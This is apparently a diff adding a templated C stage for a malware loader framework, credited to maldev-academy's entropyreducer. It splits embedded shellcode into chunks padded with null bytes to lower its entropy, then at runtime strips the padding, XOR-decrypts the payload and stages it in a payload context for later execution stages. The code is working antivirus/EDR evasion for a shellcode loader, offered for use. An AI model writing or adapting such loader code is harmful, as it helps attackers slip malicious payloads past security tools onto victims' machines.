@@ -1,0 +1,176 @@
+// Slot 1: Entropy Reduction (TRUE from maldev-academy/entropyreducer)
+// Split shellcode into chunks, insert low-entropy padding (null bytes), reconstruct at runtime
+
+#include <stdlib.h>
+#include <string.h>
+
+// Entropy encoding parameters (passed from config)
+#ifndef BUFF_SIZE
+#define BUFF_SIZE {{ (buff_size | default(4)) if (buff_size | default(4)) > 0 else 4 }}
+#endif
+#if BUFF_SIZE <= 0
+#undef BUFF_SIZE
+#define BUFF_SIZE 4
+#endif
+
+#ifndef NULL_BYTES
+#define NULL_BYTES {{ (null_bytes | default(2)) if (null_bytes | default(2)) > 0 else 2 }}
+#endif
+#if NULL_BYTES <= 0
+#undef NULL_BYTES
+#define NULL_BYTES 1
+#endif
+
+#ifdef BUILD_TIME_ENCODER
+// Entropy encode: split shellcode into chunks, insert null bytes between chunks (used at build time)
+void entropy_encode(unsigned char* shellcode, size_t shellcode_size, unsigned char** out_encoded, size_t* out_size) {
+    size_t chunk_count = (shellcode_size + BUFF_SIZE - 1) / BUFF_SIZE;
+    size_t encoded_size = shellcode_size + (chunk_count * NULL_BYTES);
+    
+    *out_encoded = (unsigned char*)malloc(encoded_size);
+    *out_size = encoded_size;
+    
+    size_t input_idx = 0;
+    size_t output_idx = 0;
+    
+    while (input_idx < shellcode_size) {
+        // Copy chunk
+        for (size_t i = 0; i < BUFF_SIZE && input_idx < shellcode_size; i++) {
+            (*out_encoded)[output_idx++] = shellcode[input_idx++];
+        }
+        
+        // Insert null bytes (low-entropy padding)
+        for (size_t i = 0; i < NULL_BYTES; i++) {
+            (*out_encoded)[output_idx++] = 0x00;
+        }
+    }
+}
+#endif
+
+// Entropy decode: remove null bytes, reconstruct original shellcode
+void entropy_decode(PayloadContext* ctx, unsigned char* encoded, size_t encoded_size, size_t original_size, unsigned char** out_shellcode, size_t* out_size) {
+    if (original_size == 0) {
+        *out_shellcode = NULL;
+        *out_size = 0;
+        return;
+    }
+    if (ctx && ctx->alloc_local) {
+        *out_shellcode = (unsigned char*)ctx->alloc_local(original_size, PAGE_READWRITE);
+    } else {
+        // No allocator primitive available - refuse rather than malloc
+        // (cleanup path uses ctx->free_local = VirtualFree, not free())
+        *out_size = 0;
+        return;
+    }
+    if (!*out_shellcode) {
+        *out_size = 0;
+        return;
+    }
+    *out_size = original_size;
+    
+    size_t input_idx = 0;
+    size_t output_idx = 0;
+    
+    while (input_idx < encoded_size && output_idx < original_size) {
+        // Copy chunk (skip null bytes)
+        for (size_t i = 0; i < BUFF_SIZE && input_idx < encoded_size && output_idx < original_size; i++) {
+            (*out_shellcode)[output_idx++] = encoded[input_idx++];
+        }
+        
+        // Skip null bytes - bounded: never skip past encoded buffer
+        if (input_idx + NULL_BYTES <= encoded_size) {
+            input_idx += NULL_BYTES;
+        } else {
+            break;
+        }
+    }
+    // Post-condition: decoder must have consumed exactly the encoded stream
+    if (output_idx != original_size) {
+        if (ctx && ctx->free_local) ctx->free_local(*out_shellcode);
+        *out_shellcode = NULL;
+        *out_size = 0;
+        return;
+    }
+}
+
+void run_stage_1(PayloadContext* ctx) {
+    DBG("[STAGE_1: Entropy Reduction (TRUE from maldev-academy/entropyreducer)]\n");
+
+#if HAS_SHELLCODE
+#ifdef ENTROPY_ENCODED
+    // Shellcode was entropy-encoded at build time, need to decode first
+    // Placed in static storage to avoid stack overflow with large payloads
+    static const unsigned char encoded_shellcode[] = { SHELLCODE_HEX };
+    size_t encoded_size = sizeof(encoded_shellcode);
+    
+    // Get original size from orchestrator (Jinja2 variable)
+    // If not rendered, fallback to precise calculation
+    size_t original_size = {{ original_shellcode_size | default(0) }};
+    if (original_size == 0 && encoded_size > 0) {
+        size_t full_blocks = encoded_size / (BUFF_SIZE + NULL_BYTES);
+        size_t rem = encoded_size % (BUFF_SIZE + NULL_BYTES);
+        size_t rem_payload = (rem > NULL_BYTES) ? (rem - NULL_BYTES) : 0;
+        original_size = (full_blocks * BUFF_SIZE) + rem_payload;
+    }
+    
+    // Sanity check: original_size cannot exceed encoded_size
+    if (original_size > encoded_size) {
+        DBG("[ERROR] original_size (%zu) > encoded_size (%zu) - aborting entropy decode\n",
+               original_size, encoded_size);
+        return;
+    }
+    
+    // Entropy decode: remove null bytes
+    unsigned char* decoded = NULL;
+    size_t decoded_size = 0;
+    entropy_decode(ctx, (unsigned char*)encoded_shellcode, encoded_size, original_size, &decoded, &decoded_size);
+    DBG("[DEBUG] Shellcode entropy decoded: %zu -> %zu bytes\n", encoded_size, decoded_size);
+    
+    // XOR decrypt (if key exists)
+#ifdef SHELLCODE_XOR_KEY
+    if (decoded) {
+        unsigned char xor_key = SHELLCODE_XOR_KEY;
+        for (size_t i = 0; i < decoded_size; i++) {
+            decoded[i] ^= xor_key;
+        }
+        DBG("[DEBUG] Shellcode XOR decrypted\n");
+    }
+#endif
+    
+    // Store in context
+    if (decoded) {
+        ctx->shellcode = decoded;
+        ctx->shellcode_size = decoded_size;
+        ctx->ready = true;
+        DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+    } else {
+        DBG("[DEBUG] Entropy decode failed to allocate memory\n");
+    }
+#else
+    // Shellcode not entropy-encoded, allocate in heap to avoid stack overflow
+    static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
+    size_t shellcode_size = sizeof(raw_shellcode);
+    
+    // Store in context
+    ctx->shellcode = (unsigned char*)(ctx->alloc_local ? ctx->alloc_local(shellcode_size, PAGE_READWRITE) : NULL);
+    if (ctx->shellcode) {
+        memcpy(ctx->shellcode, raw_shellcode, shellcode_size);
+#ifdef SHELLCODE_XOR_KEY
+        unsigned char xor_key = SHELLCODE_XOR_KEY;
+        for (size_t i = 0; i < shellcode_size; i++) {
+            ctx->shellcode[i] ^= xor_key;
+        }
+        DBG("[DEBUG] Shellcode XOR decrypted\n");
+#endif
+        ctx->shellcode_size = shellcode_size;
+        ctx->ready = true;
+        DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+    } else {
+        DBG("[DEBUG] Stage 1 failed to allocate shellcode memory\n");
+    }
+#endif
+#else
+    DBG("[STAGE_1: No shellcode to encode/decode]\n");
+    ctx->ready = true;
+#endif
+}
